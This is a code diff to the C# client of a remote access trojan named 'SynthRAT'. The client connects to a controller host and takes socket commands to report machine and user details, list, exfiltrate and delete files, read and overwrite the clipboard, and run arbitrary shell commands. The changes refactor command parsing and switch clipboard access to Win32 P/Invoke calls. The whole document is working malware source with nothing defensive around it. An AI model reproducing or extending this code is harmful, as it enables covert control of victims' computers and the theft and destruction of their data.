@@ -2,6 +2,7 @@
 using System;
 using System.IO;
 using System.Net.Sockets;
+using System.Runtime.InteropServices;
 using System.Text;
 using System.Threading;
 using System.Threading.Tasks;
@@ -13,6 +14,9 @@ namespace SynthRAT
     /// Commands: "cmd|args" or JSON {"command":"cmd","args":"args"}
     /// Responses: "PREFIX|payload" or JSON {"command":"...","...":"..."}
     /// Large files: FILE_CHUNK|START|name|size / FILE_CHUNK|DATA|<b64> / FILE_CHUNK|END
+    ///
+    /// Clipboard is implemented via Win32 P/Invoke (user32/kernel32) — no
+    /// dependency on System.Windows.Forms, so trimming is safe.
     /// </summary>
     public sealed class ProtocolClient : IDisposable
     {
@@ -23,6 +27,29 @@ namespace SynthRAT
         private StreamWriter? _writer;
         private readonly object _writeLock = new();
         private volatile bool _running = true;
+
+        // ── Win32 clipboard P/Invoke ─────────────────────────────────────
+        [DllImport("user32.dll", SetLastError = true)]
+        private static extern bool OpenClipboard(IntPtr hWndNewOwner);
+        [DllImport("user32.dll", SetLastError = true)]
+        private static extern bool CloseClipboard();
+        [DllImport("user32.dll", SetLastError = true)]
+        private static extern bool EmptyClipboard();
+        [DllImport("user32.dll", SetLastError = true)]
+        private static extern IntPtr GetClipboardData(uint uFormat);
+        [DllImport("user32.dll", SetLastError = true)]
+        private static extern IntPtr SetClipboardData(uint uFormat, IntPtr hMem);
+        [DllImport("kernel32.dll", SetLastError = true)]
+        private static extern IntPtr GlobalAlloc(uint uFlags, UIntPtr dwBytes);
+        [DllImport("kernel32.dll", SetLastError = true)]
+        private static extern IntPtr GlobalLock(IntPtr hMem);
+        [DllImport("kernel32.dll", SetLastError = true)]
+        private static extern bool GlobalUnlock(IntPtr hMem);
+        [DllImport("kernel32.dll", SetLastError = true)]
+        private static extern IntPtr GlobalFree(IntPtr hMem);
+
+        private const uint CF_UNICODETEXT = 13;
+        private const uint GMEM_MOVEABLE = 0x0002;
 
         public ProtocolClient(string host, int port) { _host = host; _port = port; }
 
@@ -44,7 +71,7 @@ namespace SynthRAT
                 catch { break; }
                 if (line == null) break;
                 try { await DispatchAsync(line.Trim()); }
-                catch (Exception ex) { await SendAsync("ERR|" + ex.Message); }
+                catch (Exception ex) { await SendAsync("ERR|" + Escape(ex.Message)); }
             }
         }
 
@@ -56,37 +83,44 @@ namespace SynthRAT
                 try
                 {
                     using var doc = System.Text.Json.JsonDocument.Parse(line);
-                    cmd = doc.RootElement.TryGetProperty("command", out var c) ? (c.GetString() ?? "").ToLowerInvariant() : "";
+                    cmd  = doc.RootElement.TryGetProperty("command", out var c) ? (c.GetString() ?? "").ToLowerInvariant() : "";
                     args = doc.RootElement.TryGetProperty("args", out var a) ? (a.GetString() ?? "") : "";
                 }
-                catch { goto pipe; }
+                catch { (cmd, args) = SplitPipe(line); }
             }
-            else
-            {
-            pipe:
-                var idx = line.IndexOf('|');
-                cmd = (idx < 0 ? line : line.Substring(0, idx)).Trim().ToLowerInvariant();
-                args = idx < 0 ? "" : line.Substring(idx + 1);
-            }
+            else { (cmd, args) = SplitPipe(line); }
 
             switch (cmd)
             {
-                case "ping": await SendAsync("PONG"); break;
-                case "info": case "device_info": await SendAsync("INFO|" + InfoJson()); break;
-                case "storage_info": await SendAsync("STORAGE_INFO|" + StorageInfoJson()); break;
-                case "files_list": case "list_files": await SendAsync("FILES|" + ListFiles(args)); break;
-                case "file_get": case "download": await SendFileAsync(args); break;
-                case "file_delete": case "delete": await SendAsync("FILE_DELETE|" + DeleteFile(args)); break;
+                case "ping":          await SendAsync("PONG"); break;
+                case "info":
+                case "device_info":   await SendAsync("INFO|" + InfoJson()); break;
+                case "storage_info":  await SendAsync("STORAGE_INFO|" + StorageInfoJson()); break;
+                case "files_list":
+                case "list_files":    await SendAsync("FILES|" + ListFiles(args)); break;
+                case "file_get":
+                case "download":      await SendFileAsync(args); break;
+                case "file_delete":
+                case "delete":        await SendAsync("FILE_DELETE|" + DeleteFile(args)); break;
                 case "clipboard_get": await SendAsync("CLIPBOARD_GET|" + ClipboardGet()); break;
                 case "clipboard_set": await SendAsync("CLIPBOARD_SET|" + ClipboardSet(args)); break;
-                case "shell": case "exec": await SendAsync("SHELL|" + Shell(args)); break;
-                default: await SendAsync("UNKNOWN_CMD|" + cmd); break;
+                case "shell":
+                case "exec":          await SendAsync("SHELL|" + Shell(args)); break;
+                default:              await SendAsync("UNKNOWN_CMD|" + cmd); break;
             }
+        }
+
+        private static (string, string) SplitPipe(string line)
+        {
+            var idx = line.IndexOf('|');
+            return idx < 0
+                ? (line.Trim().ToLowerInvariant(), "")
+                : (line.Substring(0, idx).Trim().ToLowerInvariant(), line.Substring(idx + 1));
         }
 
         public Task SendAsync(string line)
         {
-            lock (_writeLock) { _writer!.WriteLine(line); }
+            lock (_writeLock) { try { _writer!.WriteLine(line); } catch { } }
             return Task.CompletedTask;
         }
 
@@ -110,16 +144,17 @@ namespace SynthRAT
             catch (Exception e) { await SendAsync($"FILE_GET|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"); }
         }
 
-        private static string Escape(string s) => s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\n", "\\n");
+        private static string Escape(string s) =>
+            s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\r", "").Replace("\n", "\\n");
 
         private static string InfoJson() =>
-            $"{{\"success\":true,\"platform\":\"windows\",\"hostname\":\"{Escape(Environment.MachineName)}\",\"user\":\"{Escape(Environment.UserName)}\",\"os\":\"{Escape(Environment.OSVersion.ToString())}\",\"arch\":\"{Escape(System.Runtime.InteropServices.RuntimeInformation.OSArchitecture.ToString())}\"}}";
+            $"{{\"success\":true,\"platform\":\"windows\",\"hostname\":\"{Escape(Environment.MachineName)}\",\"user\":\"{Escape(Environment.UserName)}\",\"os\":\"{Escape(Environment.OSVersion.ToString())}\",\"arch\":\"{Escape(RuntimeInformation.OSArchitecture.ToString())}\"}}";
 
         private static string StorageInfoJson()
         {
-            var drive = Path.GetPathRoot(Environment.SystemDirectory) ?? "C:\\";
-            var info = new DriveInfo(drive);
-            return $"{{\"success\":true,\"drive\":\"{Escape(drive)}\",\"total\":{info.TotalSize},\"free\":{info.AvailableFreeSpace}}}";
+            var root = Path.GetPathRoot(Environment.SystemDirectory) ?? "C:\\";
+            var info = new DriveInfo(root);
+            return $"{{\"success\":true,\"drive\":\"{Escape(root)}\",\"total\":{info.TotalSize},\"free\":{info.AvailableFreeSpace}}}";
         }
 
         private static string ListFiles(string path)
@@ -127,7 +162,7 @@ namespace SynthRAT
             try
             {
                 if (string.IsNullOrWhiteSpace(path)) path = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile);
-                if (!Directory.Exists(path)) return $"{{\"success\":false,\"error\":\"not a directory\"}}";
+                if (!Directory.Exists(path)) return "{\"success\":false,\"error\":\"not a directory\"}";
                 var sb = new StringBuilder("{\"success\":true,\"path\":\"" + Escape(path) + "\",\"entries\":[");
                 bool first = true;
                 foreach (var e in Directory.EnumerateFileSystemEntries(path))
@@ -159,17 +194,24 @@ namespace SynthRAT
         {
             try
             {
-                // System.Windows.Forms.Clipboard requires STA — use a dedicated STA thread
-                string? text = null;
-                var t = new Thread(() =>
+                if (!OpenClipboard(IntPtr.Zero))
+                    return "{\"success\":false,\"error\":\"open failed\"}";
+                try
                 {
-                    try { text = System.Windows.Forms.Clipboard.GetText(); }
-                    catch { text = null; }
-                });
-                t.SetApartmentState(ApartmentState.STA);
-                t.Start();
-                t.Join(2000);
-                return $"{{\"success\":true,\"text\":\"{Escape(text ?? "")}\"}}";
+                    var h = GetClipboardData(CF_UNICODETEXT);
+                    if (h == IntPtr.Zero)
+                        return "{\"success\":true,\"text\":\"\"}";
+                    var p = GlobalLock(h);
+                    if (p == IntPtr.Zero)
+                        return "{\"success\":false,\"error\":\"lock failed\"}";
+                    try
+                    {
+                        var text = Marshal.PtrToStringUni(p) ?? "";
+                        return $"{{\"success\":true,\"text\":\"{Escape(text)}\"}}";
+                    }
+                    finally { GlobalUnlock(h); }
+                }
+                finally { CloseClipboard(); }
             }
             catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
         }
@@ -180,10 +222,34 @@ namespace SynthRAT
             {
                 var idx = args.IndexOf('|');
                 var text = idx < 0 ? args : args.Substring(0, idx);
-                var t = new Thread(() => { try { System.Windows.Forms.Clipboard.SetText(text); } catch { } });
-                t.SetApartmentState(ApartmentState.STA);
-                t.Start();
-                t.Join(2000);
+                var bytes = Encoding.Unicode.GetBytes(text + "\0");
+                var hGlobal = GlobalAlloc(GMEM_MOVEABLE, (UIntPtr)bytes.Length);
+                if (hGlobal == IntPtr.Zero)
+                    return "{\"success\":false,\"error\":\"alloc failed\"}";
+                var p = GlobalLock(hGlobal);
+                if (p == IntPtr.Zero)
+                {
+                    GlobalFree(hGlobal);
+                    return "{\"success\":false,\"error\":\"lock failed\"}";
+                }
+                try { Marshal.Copy(bytes, 0, p, bytes.Length); }
+                finally { GlobalUnlock(hGlobal); }
+
+                if (!OpenClipboard(IntPtr.Zero))
+                {
+                    GlobalFree(hGlobal);
+                    return "{\"success\":false,\"error\":\"open failed\"}";
+                }
+                try
+                {
+                    EmptyClipboard();
+                    if (SetClipboardData(CF_UNICODETEXT, hGlobal) == IntPtr.Zero)
+                    {
+                        GlobalFree(hGlobal);
+                        return "{\"success\":false,\"error\":\"set failed\"}";
+                    }
+                }
+                finally { CloseClipboard(); }
                 return "{\"success\":true}";
             }
             catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
